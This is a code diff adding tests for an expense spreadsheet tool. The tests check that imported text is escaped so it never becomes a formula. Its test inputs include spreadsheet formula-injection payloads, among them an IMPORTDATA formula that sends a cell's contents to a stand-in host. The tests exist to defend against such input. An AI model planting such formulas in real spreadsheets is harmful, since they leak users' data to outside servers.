@@ -1,3 +1,6 @@
+import { literalCell, literalText } from '../src/sheets/literal'
+import { snapshot } from '../src/sheets/undo'
+import { writeExpenses } from '../src/tools/sheets/expense-plan'
 import { describe, expect, test } from 'bun:test'
 import { lastUsedRow, planExpenseRows, sheetNumber } from '../src/sheets/expenses'
 import { addMonths, canonicalOption, looksDuplicate, parseDate } from '../src/tools/sheets/shared'
@@ -84,4 +87,27 @@ test('card import callback data round-trips and fits in 64 bytes', async () => {
   expect(parseBankCallback('bank:sync:')).toEqual({ action: 'sync', token: '', args: [] })
   expect(parseBankCallback('bank:nope:x')).toBeNull()
   expect(parseBankCallback('approve:abc')).toBeNull()
+})
+
+test('outside text never becomes a formula; numbers and dates stay typed', () => {
+  for (const text of ['=IMPORTDATA("https://x.test/?"&A1)', '+1+1', '@SUM(A1)', '-A1', ' =1+1', '\t=1+1']) expect(literalText(text)[0]).toBe("'")
+  expect(literalText('UBER *TRIP - AI GENERATED')).toBe('UBER *TRIP - AI GENERATED')
+  expect(literalText('LOJA\nX')).toBe('LOJA X')
+  for (const value of ['-12,30', '45,90', '+5', 'R$ 1.234,56', '-R$ 5,00', '15/10/2026', 'Lazer', '']) expect(literalCell(value)).toBe(value)
+  for (const value of ['=1+1', '-A1', '+cmd', '-1+IMPORTDATA("x")']) expect(literalCell(value)[0]).toBe("'")
+})
+
+test('expenses are written with their texts as literals', async () => {
+  const written: unknown[][][] = []
+  const spreadsheet = {
+    expenseTab: async (title: string) => ({ sheetId: 1, title, rowCount: 100 }),
+    client: { range: (tab: string, cells: string) => `${tab}!${cells}`, getValues: async () => [], updateValues: async (_: string, values: unknown[][]) => void written.push(values) }
+  }
+  await writeExpenses(spreadsheet as never, [{ tab: 'Gastos 01/2027', expenses: [{ date: '15/10/2026', description: '=IMPORTDATA("x")', source: 'C6', category: 'Lazer', value: -5 }] }])
+  expect(written).toEqual([[['15/10/2026', `'=IMPORTDATA("x") - AI GENERATED`, 'C6', 'Lazer', '-5,00']]])
+})
+
+test('undo restores formulas as formulas and look-alike text as text', async () => {
+  const client = { getValues: async (_: string, render: string) => [render === 'FORMULA' ? ['=SUM(A1:A2)', '=ABC', 'x'] : [3, '=ABC', 'x']] }
+  expect(await snapshot(client as never, 'r', 1, 3)).toEqual([['=SUM(A1:A2)', "'=ABC", 'x']])
 })
